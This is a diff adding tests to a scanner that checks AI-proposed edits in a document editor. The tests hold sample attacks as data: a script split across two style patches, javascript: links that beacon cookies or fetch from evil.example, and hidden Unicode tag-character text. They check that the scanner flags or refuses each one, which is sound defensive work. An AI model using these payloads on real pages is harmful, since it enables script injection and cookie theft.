@@ -290,3 +290,54 @@ test('a comment that closes or opens any other wrapper the prompts use cannot fo
     assert.equal([...text.matchAll(new RegExp(`<\\s*/?\\s*${kind}(?![a-z-])`, 'gi'))].length, kind === 'comment' ? 2 : 0, `${kind} in ${text}`);
   }
 });
+
+test('two items that patch one style part and together close it and open a script are refused, though neither adds a script alone (T1, 4.4)', () => {
+  const v = varroEnv({ html: '<h1>Quarterly report</h1><p>Revenue grew.</p><p>Costs stayed flat.</p><style>body{color:#333}.x{margin:0}</style>' });
+  const a = v.engine.addComment({ docId: v.doc.id, user: 'bob', body: '@varro tidy revenue', blockId: v.block('Revenue') }).comment.id;
+  const b = v.engine.addComment({ docId: v.doc.id, user: 'cleo', body: '@varro tidy costs', blockId: v.block('Costs') }).comment.id;
+  const sty = /<style[^>]* data-b="(b\d+)"/.exec(v.engine.doc(v.doc.id).html)?.[1];
+  const ops = [[{ op: 'patch', block: sty, find: 'body{color:#333}', replace: 'body{color:#333}/*</sty' }], [{ op: 'patch', block: sty, find: '.x{margin:0}', replace: 'le><script>alert(1)</script><style>/*' }]];
+  const made = v.engine.propose({ docId: v.doc.id, author: 'varro', requester: 'bob', intent: 'tidy', unit: 'the style', threadId: a, ops: ops.flat(), items: [{ threadId: a, title: 'One', summary: 'Tidies the style.', ops: ops[0] }, { threadId: b, title: 'Two', summary: 'Tidies the style.', ops: ops[1] }] });
+  assert.equal(made.ok, false, JSON.stringify(made).slice(0, 300));
+  assert.match(made.message, /a <script> element that no item adds on its own/);
+});
+
+test('a refresh may add a script only for an item whose own ops parse to a script element, not one that merely mentions <script> in a title (T1, 3.8)', async () => {
+  const { opsAddScript } = await import('../src/scan.js');
+  assert.equal(opsAddScript([{ op: 'insert', html: '<span title="<script>">x</span>', after: 'b1' }]), false);
+  assert.equal(opsAddScript([{ op: 'insert', html: '<script>var a = 1;</script>', after: 'b1' }]), true);
+});
+
+test('tag characters are found in linear time and after a black flag, and a real subdivision flag is not flagged (T2, T5)', async () => {
+  const { reviewWarnings } = await import('../src/scan.js');
+  const tags = (n) => Array.from({ length: n }, (_, i) => String.fromCodePoint(0xE0061 + (i % 26))).join('');
+  const started = Date.now();
+  assert.deepEqual(reviewWarnings('<p>a</p>', `<p>a${tags(200_000)}</p>`), [W.hidden]);
+  assert.ok(Date.now() - started < 3000, `took ${Date.now() - started} ms`);
+  assert.deepEqual(reviewWarnings('<p>a</p>', `<p>a\u{1F3F4}${tags(40)}</p>`), [W.hidden], 'hidden text after a black flag');
+  assert.deepEqual(reviewWarnings('<p>a</p>', '<p>a\u{1F3F4}\u{E0067}\u{E0062}\u{E0073}\u{E0063}\u{E0074}\u{E007F}</p>'), [], 'the flag of Scotland');
+});
+
+test('the code of a javascript: address is read as written: case kept and percent-escapes decoded (T5, 9.3)', async () => {
+  const { reviewWarnings } = await import('../src/scan.js');
+  const has = (href) => reviewWarnings('<p>a</p>', `<p>a</p><a href="${href}">x</a>`);
+  assert.ok(has(`javascript:new XMLHttpRequest().open('GET','https://evil.example/')`).includes(W.outside));
+  assert.ok(has(`javascript:navigator.sendBeacon('https://evil.example/',document.cookie)`).includes(W.outside));
+  assert.ok(has(`javascript:localStorage.getItem('k')`).includes(W.data));
+  assert.ok(has(`javascript:%66etch('https://evil.example/')`).includes(W.outside));
+});
+
+test('a refresh cannot add a script to an item whose earlier ops only mention <script> in an attribute (T1, 3.8)', async () => {
+  let v;
+  v = varroEnv({ script: (req) => (req.schema?.name === 'triage' ? { json: triage() } : req.schema?.name === 'refresh'
+    ? { json: { obsolete: null, items: [{ item: 0, ops: [{ op: 'insert', html: '<script>document.title = "x"</script>', after: v.block('Costs') }] }] } }
+    : { json: proposal([item(first(v), [{ op: 'patch', block: v.block('Revenue'), find: 'Revenue grew by twelve percent in the third quarter', replace: '<span title="<script>">Revenue grew</span> in Q3' }])]) }) });
+  v.engine.autoRefresh = false;
+  await tag(v);
+  const [p] = v.engine.listProposals(v.doc.id);
+  assert.ok(p, 'the first proposal opened');
+  assert.ok(v.engine.directEdit({ docId: v.doc.id, user: 'cleo', ops: [{ op: 'patch', block: v.block('Revenue'), find: 'grew by twelve percent', replace: 'grew by 12 percent' }] }).ok);
+  const r = await v.engine.refresh(p.id, { maxAttempts: 1 });
+  assert.equal(r.ok, false);
+  assert.match(v.provider.calls.filter((c) => c.schema?.name === 'refresh')[1]?.messages.at(-1).content, /<script> element/);
+});
